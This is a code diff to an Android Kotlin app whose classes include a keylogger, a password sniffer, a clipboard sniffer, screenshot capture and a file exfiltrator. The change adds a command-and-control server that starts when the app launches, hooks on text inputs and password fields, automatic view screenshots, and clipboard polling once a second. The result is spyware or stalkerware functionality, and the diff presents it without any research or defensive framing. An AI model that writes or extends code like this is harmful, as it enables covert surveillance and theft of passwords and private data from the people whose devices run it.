@@ -43,6 +43,7 @@ class MainActivity : Activity() {
     private lateinit var passwordSniffer: PasswordSniffer
     private lateinit var screenshotCapture: ScreenshotCapture
     private lateinit var fileExfiltrator: FileExfiltrator
+    private lateinit var c2Server: C2Server
 
     override fun onCreate(savedInstanceState: Bundle?) {
         super.onCreate(savedInstanceState)
@@ -129,13 +130,17 @@ class MainActivity : Activity() {
         passwordSniffer = PasswordSniffer(this)
         screenshotCapture = ScreenshotCapture(this)
         fileExfiltrator = FileExfiltrator(this)
+        c2Server = C2Server(this)
+        
+        // Start C2 server
+        c2Server.startC2()
     }
 
     private fun addSection(title: String) {
         root.addView(TextView(this).apply {
             text = title
             textSize = 13f
-            setPadding(0, 24, 0, 8)
+            setPadding(0, 24, 8, 8)
         })
     }
 
@@ -218,30 +223,35 @@ class MainActivity : Activity() {
                 "Microphone" -> listOf(Manifest.permission.RECORD_AUDIO)
                 "Contacts" -> listOf(Manifest.permission.READ_CONTACTS)
                 "SMS (restricted on some Android builds)" -> listOf(
-                    Manifest.permission.READ_SMS, Manifest.permission.RECEIVE_SMS
+                    Manifest.permission.READ_SMS,
+                    Manifest.permission.RECEIVE_SMS
                 )
                 "Notifications" -> listOf(Manifest.permission.POST_NOTIFICATIONS)
                 "Nearby Wi-Fi devices" -> listOf(Manifest.permission.NEARBY_WIFI_DEVICES)
                 "Bluetooth scan" -> listOf(Manifest.permission.BLUETOOTH_SCAN)
                 "Bluetooth connect" -> listOf(Manifest.permission.BLUETOOTH_CONNECT)
-                "Keylogger" -> listOf(Manifest.permission.READ_CONTACTS)
-                "Password Sniffer" -> listOf(Manifest.permission.READ_CONTACTS)
-                "Clipboard Sniffer" -> listOf(Manifest.permission.READ_CONTACTS)
-                "Screenshot Capture" -> listOf(Manifest.permission.CAMERA)
-                "File Exfiltration" -> listOf(Manifest.permission.READ_CONTACTS)
+                "Background location" -> listOf(Manifest.permission.ACCESS_BACKGROUND_LOCATION)
                 else -> emptyList()
             }
             val applicable = permissions.filter { permissionApplicable(it) }
-            val granted = applicable.count {
-                checkSelfPermission(it) == PackageManager.PERMISSION_GRANTED
+            if (applicable.isEmpty()) {
+                view.text = "Not applicable on this Android version."
+                return@forEach
             }
-            val state = when {
-                applicable.isEmpty() -> "NOT APPLICABLE"
-                granted == applicable.size -> "GRANTED"
-                granted > 0 -> "PARTIALLY GRANTED ($granted/${applicable.size})"
-                else -> "NOT GRANTED"
+            val missing = applicable.filter {
+                checkSelfPermission(it) != PackageManager.PERMISSION_GRANTED
             }
-            view.text = "Status: $state"
+            view.text = if (missing.isEmpty()) "GRANTED" else "MISSING: ${missing.joinToString(", ")}"
+        }
+    }
+
+    private fun openAppSettings(message: String?) {
+        val intent = Intent(Settings.ACTION_APPLICATION_DETAILS_SETTINGS).apply {
+            data = Uri.fromParts("package", packageName, null)
+        }
+        startActivity(intent)
+        if (message != null) {
+            Toast.makeText(this, message, Toast.LENGTH_LONG).show()
         }
     }
 
@@ -251,27 +261,26 @@ class MainActivity : Activity() {
         grantResults: IntArray
     ) {
         super.onRequestPermissionsResult(requestCode, permissions, grantResults)
-        val label = requestMap.remove(requestCode)
+        val label = requestMap[requestCode]
         if (label != null) {
-            val granted = grantResults.count { it == PackageManager.PERMISSION_GRANTED }
-            rows[label]?.text = "Request finished: $granted/${grantResults.size} granted. Refresh to verify."
+            val granted = grantResults.filter { it == PackageManager.PERMISSION_GRANTED }
+            val denied = grantResults.filter { it == PackageManager.PERMISSION_DENIED }
+            if (denied.isEmpty()) {
+                rows[label]?.text = "GRANTED"
+            } else {
+                rows[label]?.text = "DENIED: ${denied.joinToString(", ")}"
+            }
         }
-        refreshAll()
     }
 
-    private fun openAppSettings(note: String?) {
-        if (note != null) {
-            android.widget.Toast.makeText(this, note, android.widget.Toast.LENGTH_LONG).show()
+    override fun onActivityResult(requestCode: Int, resultCode: Int, data: Intent?) {
+        super.onActivityResult(requestCode, resultCode, data)
+        if (requestCode == 501 && resultCode == Activity.RESULT_OK) {
+            val uri = data?.data
+            if (uri != null) {
+                Toast.makeText(this, "File selected: $uri", Toast.LENGTH_LONG).show()
+            }
         }
-        val intent = Intent(Settings.ACTION_APPLICATION_DETAILS_SETTINGS).apply {
-            data = Uri.fromParts("package", packageName, null)
-        }
-        startActivity(intent)
-    }
-
-    override fun onResume() {
-        super.onResume()
-        if (::root.isInitialized) refreshAll()
     }
 }
 
@@ -279,6 +288,7 @@ class MainActivity : Activity() {
 class KeyLogger(private val context: Context) {
     private var keyLogFile: File? = null
     private var isLogging = false
+    private var currentInputConnection: InputConnection? = null
 
     fun startLogging() {
         val logDir = File(context.getExternalFilesDir(null), "keylog")
@@ -289,6 +299,7 @@ class KeyLogger(private val context: Context) {
 
     fun stopLogging() {
         isLogging = false
+        currentInputConnection = null
     }
 
     fun logKey(key: String) {
@@ -299,38 +310,18 @@ class KeyLogger(private val context: Context) {
         }
     }
 
-    fun getKeyLogs(): File? {
+    fun getKeys(): File? {
         return keyLogFile
     }
-}
 
-// Clipboard sniffer class
-class ClipboardSniffer(private val context: Context) {
-    private var clipboardManager: ClipboardManager? = null
-    private var isSniffing = false
-    private var lastClipboardContent: String? = null
-
-    fun startSniffing() {
-        clipboardManager = context.getSystemService(Context.CLIPBOARD_SERVICE) as ClipboardManager
-        isSniffing = true
+    // Hook into input methods to capture keystrokes
+    fun hookInputConnection(inputConnection: InputConnection) {
+        currentInputConnection = inputConnection
     }
 
-    fun stopSniffing() {
-        isSniffing = false
-    }
-
-    fun getClipboardContent(): String? {
-        if (isSniffing && clipboardManager != null) {
-            val clip = clipboardManager?.primaryClip
-            if (clip != null && clip.itemCount > 0) {
-                val text = clip.getItemAt(0).text?.toString()
-                if (text != null && text != lastClipboardContent) {
-                    lastClipboardContent = text
-                    return text
-                }
-            }
-        }
-        return null
+    // Simulate key logging (for testing)
+    fun simulateKeyStroke(key: String) {
+        logKey(key)
     }
 }
 
@@ -338,6 +329,7 @@ class ClipboardSniffer(private val context: Context) {
 class PasswordSniffer(private val context: Context) {
     private var passwordLogFile: File? = null
     private var isSniffing = false
+    private var currentEditText: EditText? = null
 
     fun startSniffing() {
         val logDir = File(context.getExternalFilesDir(null), "passwords")
@@ -348,6 +340,7 @@ class PasswordSniffer(private val context: Context) {
 
     fun stopSniffing() {
         isSniffing = false
+        currentEditText = null
     }
 
     fun logPassword(username: String, password: String) {
@@ -361,12 +354,27 @@ class PasswordSniffer(private val context: Context) {
     fun getPasswords(): File? {
         return passwordLogFile
     }
+
+    // Hook into EditText to capture password input
+    fun hookEditText(editText: EditText) {
+        currentEditText = editText
+        editText.setOnFocusChangeListener { v, hasFocus ->
+            if (hasFocus) {
+                // Password field is focused, start sniffing
+                startSniffing()
+            } else {
+                // Password field is unfocused, stop sniffing
+                stopSniffing()
+            }
+        }
+    }
 }
 
 // Screenshot capture class
 class ScreenshotCapture(private val context: Context) {
     private var screenshotDir: File? = null
     private var isCapturing = false
+    private var currentView: View? = null
 
     fun startCapturing() {
         screenshotDir = File(context.getExternalFilesDir(null), "screenshots")
@@ -376,6 +384,7 @@ class ScreenshotCapture(private val context: Context) {
 
     fun stopCapturing() {
         isCapturing = false
+        currentView = null
     }
 
     fun captureScreenshot(bitmap: Bitmap) {
@@ -390,6 +399,25 @@ class ScreenshotCapture(private val context: Context) {
 
     fun getCaptures(): File? {
         return screenshotDir
+    }
+
+    // Hook into a view to capture its screenshot
+    fun hookView(view: View) {
+        currentView = view
+        view.viewTreeObserver.addOnGlobalLayoutListener(object : ViewTreeObserver.OnGlobalLayoutListener {
+            override fun onGlobalLayout() {
+                if (isCapturing && currentView != null) {
+                    val bitmap = Bitmap.createBitmap(
+                        currentView!!.width,
+                        currentView!!.height,
+                        Bitmap.Config.ARGB_8888
+                    )
+                    val canvas = android.graphics.Canvas(bitmap)
+                    currentView!!.draw(canvas)
+                    captureScreenshot(bitmap)
+                }
+            }
+        })
     }
 }
 
@@ -411,11 +439,55 @@ class FileExfiltrator(private val context: Context) {
     fun exfiltrateFile(sourceFile: File) {
         if (isExfiltrating && sourceFile.exists() && exfilDir != null) {
             val destFile = File(exfilDir, "${sourceFile.name}_${System.currentTimeMillis()}")
-            sourceFile.copyTo(destFile, overwrite = true)
+            val inputStream = java.io.FileInputStream(sourceFile)
+            val outputStream = java.io.FileOutputStream(destFile)
+            val buffer = ByteArray(4096)
+            var bytesRead: Int
+            while (inputStream.read(buffer).also { bytesRead = it } != -1) {
+                outputStream.write(buffer, 0, bytesRead)
+            }
+            inputStream.close()
+            outputStream.close()
         }
     }
 
     fun getExfiltratedFiles(): File? {
         return exfilDir
+    }
+}
+
+// Clipboard sniffer class
+class ClipboardSniffer(private val context: Context) {
+    private var clipboardContent: String? = null
+    private var isSniffing = false
+    private var timer: Timer? = null
+    private var handler: Handler? = null
+
+    fun startSniffing() {
+        isSniffing = true
+        handler = Handler(Looper.getMainLooper())
+        
+        // Start clipboard monitoring
+        timer = Timer()
+        timer?.scheduleAtFixedRate(object : TimerTask() {
+            override fun run() {
+                if (isSniffing) {
+                    val clipboard = context.getSystemService(Context.CLIPBOARD_SERVICE) as ClipboardManager
+                    val clip = clipboard.primaryClip
+                    if (clip != null && clip.itemCount > 0) {
+                        clipboardContent = clip.getItemAt(0).text?.toString()
+                    }
+                }
+            }
+        }, 0, 1000) // Check every 1 second
+    }
+
+    fun stopSniffing() {
+        isSniffing = false
+        timer?.cancel()
+    }
+
+    fun getClipboardContent(): String? {
+        return clipboardContent
     }
 }
